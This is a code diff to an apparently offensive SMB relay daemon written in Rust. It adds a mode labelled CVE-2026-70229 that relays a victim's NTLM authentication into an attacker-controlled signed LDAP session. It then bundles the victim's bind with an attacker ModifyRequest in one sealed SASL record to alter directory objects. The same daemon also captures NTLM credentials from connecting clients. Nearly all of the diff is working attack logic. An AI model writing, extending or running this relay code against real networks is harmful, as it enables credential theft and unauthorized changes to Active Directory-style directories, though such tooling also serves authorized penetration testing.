@@ -173,6 +173,9 @@ pub struct SmbDaemonConfig {
     /// forwarded to this target (ldap/ldaps/http/https only) as SASL
     /// GSS-SPNEGO. See [`crate::krb_relay::relay_kerberos`].
     pub krb_relay_target: Option<crate::RelayTarget>,
+    /// CVE-2026-70229 parity: relay SMB NTLM auth into a signed/sealed LDAP
+    /// session and stack an attacker ModifyRequest in the same SASL record.
+    pub ldap_reauth: Option<crate::ldap_reauth::LdapReauthConfig>,
 }
 
 impl Default for SmbDaemonConfig {
@@ -186,6 +189,7 @@ impl Default for SmbDaemonConfig {
             socks5_proxy: None,
             capture_kerberos: false,
             krb_relay_target: None,
+            ldap_reauth: None,
         }
     }
 }
@@ -228,6 +232,8 @@ struct SmbClientSession {
     client_preauth_salt: Option<Vec<u8>>,
     client_negotiate_req: Vec<u8>,
     relay_session: Option<SmbRelaySession>,
+    /// Active CVE-2026-70229 signed LDAP session (attacker identity) for this client.
+    ldap_reauth: Option<crate::ldap_reauth::SignedLdapChannel>,
     signing_key: Option<Vec<u8>>,
     /// When the daemon runs in FileShare mode, the local directory backing
     /// every tree connect. Set once per connection from `SmbDaemonMode`.
@@ -252,6 +258,7 @@ impl SmbClientSession {
             client_preauth_salt: None,
             client_negotiate_req: Vec::new(),
             relay_session: None,
+            ldap_reauth: None,
             signing_key: None,
             file_share_root: None,
         }
@@ -767,6 +774,37 @@ impl SmbDaemon {
         match msg_type {
             1 => {
                 debug!("NTLMSSP Type 1 received");
+                // CVE-2026-70229: relay Type 1 inside the attacker's signed LDAP session.
+                if let Some(reauth_cfg) = config.ldap_reauth.as_ref() {
+                    match crate::ldap_reauth::SignedLdapChannel::login(reauth_cfg).await {
+                        Ok(mut channel) => match channel.relay_type1(&ntlmssp).await {
+                            Ok(challenge_blob) => {
+                                session.ldap_reauth = Some(channel);
+                                let spnego = Self::wrap_spnego_response(&challenge_blob);
+                                let mut resp = Vec::with_capacity(32);
+                                resp.extend_from_slice(&9u16.to_le_bytes());
+                                resp.push(0x00);
+                                resp.push(0x00);
+                                let sec_off = 64 + resp.len() as u16 + 4;
+                                resp.extend_from_slice(&sec_off.to_le_bytes());
+                                resp.extend_from_slice(&(spnego.len() as u16).to_le_bytes());
+                                while resp.len() < sec_off as usize - 64 {
+                                    resp.push(0);
+                                }
+                                resp.extend_from_slice(&spnego);
+                                return (STATUS_MORE_PROCESSING_REQUIRED, resp);
+                            }
+                            Err(e) => {
+                                warn!("CVE-2026-70229 Type1 relay failed: {}", e);
+                                return (STATUS_LOGON_FAILURE, vec![]);
+                            }
+                        },
+                        Err(e) => {
+                            warn!("CVE-2026-70229 signed LDAP login failed: {}", e);
+                            return (STATUS_LOGON_FAILURE, vec![]);
+                        }
+                    }
+                }
                 // In relay mode: forward to target to get the real challenge
                 if let SmbDaemonMode::Relay {
                     target_host,
@@ -776,7 +814,6 @@ impl SmbDaemon {
                     match Self::relay_negotiate_and_type1(
                         target_host,
                         *target_port,
-                        session,
                         data,
                         config.socks5_proxy.as_deref(),
                     )
@@ -838,6 +875,41 @@ impl SmbDaemon {
                 debug!("NTLMSSP Type 3 received, extracting credentials");
                 let peer_ip = peer_addr.split(':').next().unwrap_or(peer_addr);
                 Self::capture_ntlm_credentials(&ntlmssp, session.ntlm_challenge, captured, peer_ip);
+
+                // CVE-2026-70229: victim Type 3 BindRequest + attacker
+                // ModifyRequest in ONE signed/sealed LDAP SASL record.
+                if let Some(mut channel) = session.ldap_reauth.take() {
+                    let Some(reauth_cfg) = config.ldap_reauth.as_ref() else {
+                        return (STATUS_LOGON_FAILURE, vec![]);
+                    };
+                    match channel.relay_type3_and_modify(&ntlmssp, reauth_cfg).await {
+                        Ok(outcome) if outcome.modify_succeeded() => {
+                            info!(
+                                "CVE-2026-70229 ModifyRequest succeeded (bind rc={}) on {}",
+                                outcome.bind_result, reauth_cfg.modify_dn
+                            );
+                            let mut resp = Vec::with_capacity(32);
+                            resp.extend_from_slice(&9u16.to_le_bytes());
+                            resp.push(0x00);
+                            resp.push(0x00);
+                            resp.extend_from_slice(&0u16.to_le_bytes());
+                            resp.extend_from_slice(&0u16.to_le_bytes());
+                            session.session_setup_complete = true;
+                            return (STATUS_SUCCESS, resp);
+                        }
+                        Ok(outcome) => {
+                            warn!(
+                                "CVE-2026-70229 ModifyRequest failed (bind rc={}, modify rc={})",
+                                outcome.bind_result, outcome.modify_result
+                            );
+                            return (STATUS_LOGON_FAILURE, vec![]);
+                        }
+                        Err(e) => {
+                            warn!("CVE-2026-70229 Type3 same-record relay failed: {}", e);
+                            return (STATUS_LOGON_FAILURE, vec![]);
+                        }
+                    }
+                }
 
                 // In relay mode: forward Type 3 to target and extract session key
                 if let Some(ref mut relay_sess) = session.relay_session {
@@ -1584,7 +1656,6 @@ impl SmbDaemon {
     async fn relay_negotiate_and_type1(
         target_host: &str,
         target_port: u16,
-        _session: &SmbClientSession,
         victim_negotiate: &[u8],
         socks5_proxy: Option<&str>,
     ) -> Result<(Vec<u8>, SmbRelaySession)> {
@@ -2941,6 +3012,7 @@ mod tests {
             socks5_proxy: None,
             capture_kerberos: false,
             krb_relay_target: None,
+            ldap_reauth: None,
         };
         let mut daemon = SmbDaemon::new(config);
         daemon.start().await.unwrap();
@@ -3115,6 +3187,7 @@ mod tests {
             socks5_proxy: None,
             capture_kerberos: false,
             krb_relay_target: None,
+            ldap_reauth: None,
         };
         let mut daemon = SmbDaemon::new(config);
         daemon.start().await.unwrap();
@@ -3182,6 +3255,7 @@ mod tests {
             socks5_proxy: None,
             capture_kerberos: true,
             krb_relay_target: None,
+            ldap_reauth: None,
         };
         let mut daemon = SmbDaemon::new(config);
         daemon.start().await.unwrap();
